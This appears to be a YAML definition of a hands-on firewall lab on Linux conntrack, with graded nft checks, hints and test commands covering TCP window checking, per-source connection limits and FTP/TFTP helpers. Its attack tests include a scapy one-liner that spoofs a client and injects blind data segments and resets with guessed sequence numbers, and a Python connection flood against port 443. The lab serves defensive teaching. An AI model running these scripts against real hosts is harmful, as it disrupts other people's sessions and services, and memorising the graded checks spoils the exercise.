@@ -1,0 +1,87 @@
+title: "Conntrack beyond states: windows, limits and helpers"
+uid: 01MA3VFV7HE274VHTQB15TT4FC
+duration: 40
+summary: Watch conntrack check every TCP segment against the window, drop blind segments injected into a live session, cap connections per source with ct count, and let passive FTP and TFTP through with helpers instead of a wide port range.
+objectives:
+  - Read a conntrack entry and its events, and say which TCP segments conntrack marks invalid and why
+  - Drop and count invalid packets before the policy, and show what liberal window tracking would let through
+  - Limit new connections per source address with a dynamic set and ct count, and read the set
+  - Assign the FTP and TFTP helpers to one server explicitly, and explain the related data flows they open
+
+checks:
+  - name: "Task 1: fw1 drops and counts invalid packets before its policy"
+    node: fw1
+    via: sh
+    attack: "Blind segments into the status feed"
+    cmd: nft -j list ruleset
+    jq: '[.nftables[] | select(.rule) | .rule.expr | select(any(.[]; .match.left.ct.key? == "state" and (.match.right == "invalid" or .match.right == ["invalid"])) and any(.[]; has("drop"))) | .[] | select(.counter) | .counter.packets] | (add // 0) > 0'
+    hint: Run Blind segments into the status feed in Tests, then nft list ruleset on fw1. Which rule counts packets whose ct state is invalid?
+  - name: "Baseline: conntrack checks TCP windows strictly (tcp_be_liberal is 0)"
+    baseline: true
+    node: fw1
+    via: sh
+    cmd: sysctl -n net.netfilter.nf_conntrack_tcp_be_liberal
+    regex: "^0\\s*$"
+    hint: Task 1 asks you to set it back to 0 after the experiment.
+  - name: "Task 2: a connection flood from one source hits fw1's per-source limit"
+    node: fw1
+    via: sh
+    attack: "Connection flood to web's HTTPS"
+    cmd: nft -j list ruleset
+    jq: '[.nftables[] | select(.rule) | .rule.expr | select(any(.[]; .set.stmt? != null and any(.set.stmt[]; has("ct count")))) | .[] | select(.counter) | .counter.packets] | (add // 0) > 0'
+    hint: Run Connection flood to web's HTTPS, then nft list ruleset on fw1 and look at the rule with ct count.
+  - name: "Baseline: client still fetches web's page"
+    baseline: true
+    node: client
+    via: sh
+    cmd: curl -s -m 3 http://192.168.20.10/
+    contains: "hello from web"
+    hint: Run client fetches web in Tests.
+  - name: "Task 3: client downloads from ftp1 over passive and active FTP, and over TFTP"
+    node: client
+    via: sh
+    cmd: "curl -s -m 5 ftp://192.168.21.10/pub/firmware.txt && curl -s -m 5 -P - ftp://192.168.21.10/pub/firmware.txt && curl -s -m 5 tftp://192.168.21.10/firmware.txt"
+    regex: "(?s)firmware 2\\.4\\.1.*firmware 2\\.4\\.1.*firmware 2\\.4\\.1"
+    hint: Run the three downloads from Tests and watch fw1 with conntrack -E. Which flows does fw1 drop, and why aren't they related?
+  - name: "Task 3: the helpers name only ftp1, and no wide port range is open"
+    node: fw1
+    via: sh
+    cmd: "nft list ruleset | awk '/1024-65535/ {bad=1} /ct helper set/ {n++; if ($0 !~ /192\\.168\\.21\\.10/) bad=1} END {print (n >= 2 && !bad) ? \"HELPERS-SCOPED\" : \"NOT-SCOPED\"}'"
+    contains: "HELPERS-SCOPED"
+    hint: Look at the rules with ct helper set in nft list ruleset. Does each one name ftp1's address?
+
+tests:
+  - name: "Blind segments into the status feed"
+    node: attacker
+    attack: true
+    cmd: >-
+      python3 -c "from scapy.all import *; conf.verb=0;
+      [send(IP(src='192.168.10.10',dst='192.168.20.10')/TCP(sport=40100,dport=9000,flags='PA',seq=(i<<29)+777,ack=1)/Raw(b'ATTACKER')) for i in range(8)];
+      [send(IP(src='192.168.10.10',dst='192.168.20.10')/TCP(sport=40100,dport=9000,flags='R',seq=(i<<29)+777)) for i in range(8)];
+      print('sent 8 data segments and 8 resets as client:40100 -> web:9000, sequence numbers guessed')"
+    description: The attacker pretends to be client inside its status-feed session and guesses sequence numbers, eight data segments and eight resets spread across the 32-bit range.
+  - name: "Connection flood to web's HTTPS"
+    node: attacker
+    attack: true
+    cmd: |
+      python3 - <<'PY'
+      import socket, time
+      held, refused = [], 0
+      for i in range(20):
+          s = socket.socket(); s.settimeout(2)
+          try:
+              s.connect(("192.168.20.10", 443)); held.append(s)
+          except OSError:
+              refused += 1
+      print(len(held), "connections open,", refused, "refused")
+      time.sleep(3)
+      PY
+    description: The attacker opens 20 TCP connections to web's port 443 at once and holds them for 3 seconds.
+  - name: "Downloads from ftp1 (passive FTP, active FTP, TFTP)"
+    node: client
+    cmd: "for u in 'ftp://192.168.21.10/pub/firmware.txt' '-P - ftp://192.168.21.10/pub/firmware.txt' 'tftp://192.168.21.10/firmware.txt'; do printf '%s: ' \"$u\"; curl -s -m 5 $u || echo 'failed'; done"
+    description: The same file three ways from ftp1. Each opens a second flow, the data, that the firewall must allow.
+  - name: "fw1: conntrack events for 10 s"
+    node: fw1
+    cmd: timeout 10 conntrack -E -o timestamp 2>&1 | head -40
+    description: Every conntrack event (new, update, destroy) on fw1 for 10 seconds. Run a test meanwhile.
